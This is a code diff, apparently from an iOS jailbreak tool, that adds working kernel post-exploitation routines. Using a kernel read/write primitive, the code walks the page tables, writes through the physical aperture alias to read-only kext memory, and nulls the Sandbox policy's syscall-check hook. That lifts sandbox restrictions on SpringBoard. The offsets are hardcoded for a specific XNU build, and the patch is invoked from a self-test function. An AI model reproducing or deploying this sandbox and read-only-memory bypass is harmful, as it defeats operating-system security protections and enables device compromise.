@@ -3,6 +3,7 @@
 #import "TCProcess.h"
 #import "TCWatcher.h"
 #import "duo_milestone.h"
+#import "krw.h"
 
 #import <crt_externs.h>
 #import <dlfcn.h>
@@ -755,6 +756,219 @@ static BOOL EPEnsureLPPWait(TCKernel *kernel, uint64_t proc) {
     return lfOK && pfWrote && pflagBack == pflagNext;
 }
 
+/* Kernel TTBR1 translation-table root globals located statically in XNU
+ * 24A446 pmap_bootstrap (adrp/ldr/stp pattern): cpu_tte (root VA) and
+ * cpu_ttep (root PA). 47-bit VA / 16 KiB granule -> indices at shifts
+ * 36, 25, 14 (11 bits each). */
+#define EP_CPU_TTE_STATIC  0xfffffe0007d95a20ULL
+#define EP_CPU_TTEP_STATIC 0xfffffe0007d95a18ULL
+#define EP_PTE_PAGE_MASK   0x0000ffffffffc000ULL
+#define EP_SANDBOX_TEXT_STATIC 0xfffffe000a854670ULL
+#define EP_SANDBOX_TEXT_SIZE   0x3a924ULL
+
+static uint64_t EPApertureAlias(TCKernel *kernel, uint64_t physical) {
+    (void)kernel;
+    uint64_t alias = 0;
+    if (krw_kphys_alias(physical & ~0x3fffULL, &alias) != KRWStatusOK)
+        return 0;
+    return alias;
+}
+
+static BOOL EPKernelVAToPA(TCKernel *kernel, uint64_t kva, uint64_t *paOut,
+                           NSString **why) {
+    uint64_t rootVA = 0, rootPA = 0;
+    if (!EPRead(kernel, EP_CPU_TTE_STATIC + kernel.kernelSlide, &rootVA, 8) ||
+        !EPRead(kernel, EP_CPU_TTEP_STATIC + kernel.kernelSlide, &rootPA, 8)) {
+        if (why) *why = @"cpu_tte/cpu_ttep unreadable";
+        return NO;
+    }
+    rootVA = EPNormalizePointer(rootVA);
+    if (!EPIsKernelPointer(rootVA) || !rootPA || (rootPA & 0x3fff) ||
+        ((rootVA & 0x3fff) != (rootPA & 0x3fff))) {
+        if (why) *why = [NSString stringWithFormat:
+            @"invalid kernel root VA=0x%llx PA=0x%llx", rootVA, rootPA];
+        return NO;
+    }
+    uint64_t tableVA = rootVA;
+    for (int level = 0; level < 3; ++level) {
+        uint64_t index = (kva >> (36 - level * 11)) & 0x7ffULL;
+        uint64_t entry = 0;
+        if (!EPRead(kernel, tableVA + index * 8, &entry, 8)) {
+            if (why) *why = [NSString stringWithFormat:
+                @"level %d table read failed at 0x%llx",
+                level, (unsigned long long)(tableVA + index * 8)];
+            return NO;
+        }
+        uint64_t kind = entry & 3;
+        if (kind == 1) {
+            if (level == 2) {
+                *paOut = (entry & 0x0000fffffe000000ULL) |
+                    (kva & 0x1ffffffULL);
+                return YES;
+            }
+            if (level == 1) {
+                *paOut = (entry & 0x0000fff000000000ULL) |
+                    (kva & 0xfffffffffULL);
+                return YES;
+            }
+            if (why) *why = @"level-0 block mapping";
+            return NO;
+        }
+        if (kind != 3) {
+            if (why) *why = [NSString stringWithFormat:
+                @"level %d entry 0x%llx invalid", level,
+                (unsigned long long)entry];
+            return NO;
+        }
+        uint64_t nextPA = entry & EP_PTE_PAGE_MASK;
+        if (level == 2) {
+            *paOut = nextPA | (kva & 0x3fffULL);
+            return YES;
+        }
+        uint64_t alias = EPApertureAlias(kernel, nextPA);
+        if (!alias) {
+            if (why) *why = [NSString stringWithFormat:
+                @"no aperture alias for table PA=0x%llx level=%d",
+                (unsigned long long)nextPA, level];
+            return NO;
+        }
+        tableVA = alias;
+    }
+    return NO;
+}
+
+/* Write through the kernel physical aperture alias. The target page may be a
+ * read-only kext __DATA_CONST page in its normal kernel mapping; the aperture
+ * alias is the writable mapping XNU uses for page tables. */
+static BOOL EPWriteKernelRO(TCKernel *kernel, uint64_t kva,
+                            const void *data, size_t size) {
+    uint64_t pa = 0;
+    NSString *why = nil;
+    if (!EPKernelVAToPA(kernel, kva, &pa, &why)) {
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPPATCH walk failed kva=0x%llx why=%@",
+            (unsigned long long)kva, why ?: @"unknown"]);
+        return NO;
+    }
+    uint64_t page = pa & ~0x3fffULL;
+    uint64_t alias = EPApertureAlias(kernel, page);
+    if (!alias) {
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPPATCH no aperture alias kva=0x%llx pa=0x%llx",
+            (unsigned long long)kva, (unsigned long long)pa]);
+        return NO;
+    }
+    uint64_t target = alias + (pa & 0x3fffULL);
+    uint8_t expect[32] = {0}, observed[32] = {0};
+    EPRead(kernel, kva, expect, sizeof(expect) < size ? sizeof(expect) : size);
+    EPRead(kernel, target, observed, sizeof(observed) < size ? sizeof(observed) : size);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPPATCH alias kva=0x%llx pa=0x%llx page=0x%llx alias=0x%llx target=0x%llx",
+        (unsigned long long)kva, (unsigned long long)pa,
+        (unsigned long long)page, (unsigned long long)alias,
+        (unsigned long long)target]);
+    if (memcmp(expect, observed, sizeof(expect) < size ? sizeof(expect) : size) != 0) {
+        TCTweakCoreWatcherLog(@"EPPATCH alias content mismatch; aborting");
+        return NO;
+    }
+    BOOL wrote = [kernel writeBuffer:target input:data size:size];
+    uint8_t back[32] = {0};
+    BOOL backOK = EPRead(kernel, target, back, sizeof(back) < size ? sizeof(back) : size);
+    uint64_t backWord = 0;
+    memcpy(&backWord, back, sizeof(backWord));
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPPATCH aperture write wrote=%d backOK=%d first=0x%llx",
+        wrote, backOK, (unsigned long long)backWord]);
+    return wrote && backOK;
+}
+
+/* Null Sandbox's mpo_proc_check_syscall_unix hook (mac_policy_ops+0x3e0) in
+ * the read-only kext __DATA_CONST ops table via its writable physical
+ * aperture alias. This lifts the protobox syscall allowlist (which blocks
+ * SYS_ptrace from SpringBoard) while leaving Sandbox's other hooks intact. */
+static BOOL EPTryPatchSandboxSyscallHook(TCKernel *kernel) {
+    uint64_t listAddr = 0xfffffe0007e9b0c0ULL + kernel.kernelSlide;
+    uint32_t hdr[6] = {0};
+    uint64_t entriesRaw = 0;
+    if (!EPRead(kernel, listAddr, hdr, sizeof(hdr)) ||
+        !EPRead(kernel, listAddr + 0x18, &entriesRaw, sizeof(entriesRaw))) {
+        TCTweakCoreWatcherLog(@"EPPATCH policy list unreadable");
+        return NO;
+    }
+    uint64_t entries = EPNormalizePointer(entriesRaw);
+    uint32_t count = hdr[2] + 1;
+    if (count > 8) count = 8;
+    uint64_t sandboxOps = 0;
+    for (uint32_t i = 0; i < count && EPIsKernelPointer(entries); ++i) {
+        uint64_t mpcRaw = 0, namePtrRaw = 0, opsRaw = 0;
+        char name[32] = {0};
+        if (!EPRead(kernel, entries + (uint64_t)i * 8, &mpcRaw, 8) ||
+            !mpcRaw) continue;
+        uint64_t mpc = EPNormalizePointer(mpcRaw);
+        if (!EPIsKernelPointer(mpc)) continue;
+        if (EPRead(kernel, mpc, &namePtrRaw, 8)) {
+            uint64_t np = EPNormalizePointer(namePtrRaw);
+            if (EPIsKernelPointer(np)) {
+                (void)EPRead(kernel, np, name, sizeof(name) - 1);
+            }
+        }
+        if (strstr(name, "Sandbox")) {
+            if (EPRead(kernel, mpc + 0x20, &opsRaw, 8)) {
+                sandboxOps = EPNormalizePointer(opsRaw);
+            }
+            break;
+        }
+    }
+    if (!EPIsKernelPointer(sandboxOps)) {
+        TCTweakCoreWatcherLog(@"EPPATCH Sandbox ops not found");
+        return NO;
+    }
+    uint64_t hook = 0;
+    if (!EPRead(kernel, sandboxOps + 0x3e0, &hook, 8)) {
+        TCTweakCoreWatcherLog(@"EPPATCH hook read failed");
+        return NO;
+    }
+    uint64_t hookNorm = EPNormalizePointer(hook);
+    uint64_t textLo = EP_SANDBOX_TEXT_STATIC + kernel.kernelSlide;
+    uint64_t textHi = textLo + EP_SANDBOX_TEXT_SIZE;
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPPATCH sandbox ops=0x%llx hook3e0=0x%llx norm=0x%llx range=[0x%llx,0x%llx)",
+        (unsigned long long)sandboxOps, (unsigned long long)hook,
+        (unsigned long long)hookNorm, (unsigned long long)textLo,
+        (unsigned long long)textHi]);
+    if (hookNorm < textLo || hookNorm >= textHi) {
+        TCTweakCoreWatcherLog(@"EPPATCH hook not in Sandbox __TEXT_EXEC; aborting");
+        return NO;
+    }
+    if (hook == 0) {
+        TCTweakCoreWatcherLog(@"EPPATCH hook already null");
+        return YES;
+    }
+    /* Validate the VA->PA->aperture write path on a harmless writable global
+     * (msgbufp pointer at 0xfffffe000b646748) by rewriting its current value. */
+    uint64_t msgbufSlot = 0xfffffe000b646748ULL + kernel.kernelSlide;
+    uint64_t msgbufValue = 0;
+    if (EPRead(kernel, msgbufSlot, &msgbufValue, 8) && msgbufValue) {
+        BOOL probeOK = EPWriteKernelRO(kernel, msgbufSlot, &msgbufValue, 8);
+        uint64_t msgbufAgain = 0;
+        (void)EPRead(kernel, msgbufSlot, &msgbufAgain, 8);
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPPATCH RW probe msgbufp=0x%llx same=0x%llx writePathOK=%d",
+            (unsigned long long)msgbufValue,
+            (unsigned long long)msgbufAgain,
+            probeOK && msgbufAgain == msgbufValue]);
+        if (!probeOK || msgbufAgain != msgbufValue) return NO;
+    }
+    uint64_t zero = 0;
+    BOOL ok = EPWriteKernelRO(kernel, sandboxOps + 0x3e0, &zero, 8);
+    uint64_t backVA = ~0ULL;
+    (void)EPRead(kernel, sandboxOps + 0x3e0, &backVA, 8);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPPATCH syscall-unix hook nulled ok=%d back=0x%llx",
+        ok, (unsigned long long)backVA]);
+    return ok && backVA == 0;
+}
+
 BOOL TCExecProbeSelfTest(NSString **summary, NSError **error) {
     TCKernel *kernel = TCKernel.shared;
     if (!kernel.ready) {
@@ -876,6 +1090,7 @@ BOOL TCExecProbeSelfTest(NSString **summary, NSError **error) {
         EPDumpCredLabel(kernel, sbInfo.procAddress, "SpringBoard",
                         amfiSlot, sbSlot);
     }
+    EPTryPatchSandboxSyscallHook(kernel);
     void *page = mmap(NULL, 0x4000, PROT_READ | PROT_WRITE,
                       MAP_PRIVATE | MAP_ANON, -1, 0);
     if (page == MAP_FAILED) {
